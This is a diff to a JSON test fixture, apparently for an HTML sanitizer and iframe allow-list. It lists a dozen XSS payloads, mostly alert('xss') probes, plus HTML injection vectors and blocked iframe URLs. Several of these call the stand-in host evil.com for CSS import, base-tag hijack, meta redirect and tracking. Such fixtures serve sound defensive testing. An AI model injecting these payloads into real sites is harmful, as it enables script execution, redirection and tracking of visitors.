@@ -1,9 +1,118 @@
 {
-  "description": "XSS injection vectors and malicious payloads for security testing",
-  "vectors": [
-    "<img src=\"x\" onerror=\"alert(1)\">",
-    "<svg onload=\"alert(1)\">",
-    "<iframe src=\"javascript:alert(1)\">",
-    "<script>alert(1)</script>"
+  "xssVectors": [
+    {
+      "name": "img onerror",
+      "payload": "<img src=\"x\" onerror=\"alert('xss')\">",
+      "description": "Image tag with onerror handler"
+    },
+    {
+      "name": "svg onload",
+      "payload": "<svg onload=\"alert('xss')\"></svg>",
+      "description": "SVG with onload handler"
+    },
+    {
+      "name": "script tag",
+      "payload": "<script>alert('xss')</script>",
+      "description": "Direct script injection"
+    },
+    {
+      "name": "onclick handler",
+      "payload": "<div onclick=\"alert('xss')\">Click me</div>",
+      "description": "Div with onclick handler"
+    },
+    {
+      "name": "javascript protocol",
+      "payload": "<a href=\"javascript:alert('xss')\">Link</a>",
+      "description": "Link with javascript: protocol"
+    },
+    {
+      "name": "body onload",
+      "payload": "<body onload=\"alert('xss')\">",
+      "description": "Body tag with onload handler"
+    },
+    {
+      "name": "input autofocus",
+      "payload": "<input onfocus=\"alert('xss')\" autofocus>",
+      "description": "Input with onfocus and autofocus"
+    },
+    {
+      "name": "marquee onstart",
+      "payload": "<marquee onstart=\"alert('xss')\"></marquee>",
+      "description": "Marquee with onstart handler"
+    },
+    {
+      "name": "details ontoggle",
+      "payload": "<details open ontoggle=\"alert('xss')\"></details>",
+      "description": "Details with ontoggle handler"
+    },
+    {
+      "name": "style import",
+      "payload": "<style>@import 'http://evil.com/xss.css';</style>",
+      "description": "CSS import from external source"
+    },
+    {
+      "name": "data protocol",
+      "payload": "<img src=\"data:text/html,<script>alert('xss')</script>\">",
+      "description": "Data URI with embedded script"
+    },
+    {
+      "name": "form redirect",
+      "payload": "<form action=\"javascript:alert('xss')\"><input type=\"submit\" value=\"Submit\"></form>",
+      "description": "Form targeting javascript protocol"
+    }
+  ],
+  "invalidIframes": [
+    {
+      "url": "https://evil.com/malware.html",
+      "reason": "Not on whitelist"
+    },
+    {
+      "url": "https://phishing.site/steal-credentials",
+      "reason": "Not on whitelist"
+    },
+    {
+      "url": "data:text/html,<script>alert('xss')</script>",
+      "reason": "Data protocol not allowed"
+    },
+    {
+      "url": "javascript:alert('xss')",
+      "reason": "JavaScript protocol not allowed"
+    }
+  ],
+  "validIframes": [
+    {
+      "url": "https://www.youtube.com/embed/dQw4w9WgXcQ",
+      "provider": "YouTube"
+    },
+    {
+      "url": "https://www.figma.com/embed?link_key=abc123def456",
+      "provider": "Figma"
+    },
+    {
+      "url": "https://platform.twitter.com/embed/Tweet.html?id=1234567890",
+      "provider": "Twitter"
+    }
+  ],
+  "htmlInjectionVectors": [
+    {
+      "name": "base tag",
+      "payload": "<base href=\"http://evil.com/\">",
+      "description": "Base tag redirect"
+    },
+    {
+      "name": "meta refresh",
+      "payload": "<meta http-equiv=\"refresh\" content=\"0;url=http://evil.com\">",
+      "description": "Meta refresh redirect"
+    },
+    {
+      "name": "link prefetch",
+      "payload": "<link rel=\"prefetch\" href=\"http://evil.com/track\">",
+      "description": "Link prefetch tracking"
+    },
+    {
+      "name": "object tag",
+      "payload": "<object data=\"http://evil.com/flash.swf\"></object>",
+      "description": "Object tag loading external content"
+    }
   ]
 }
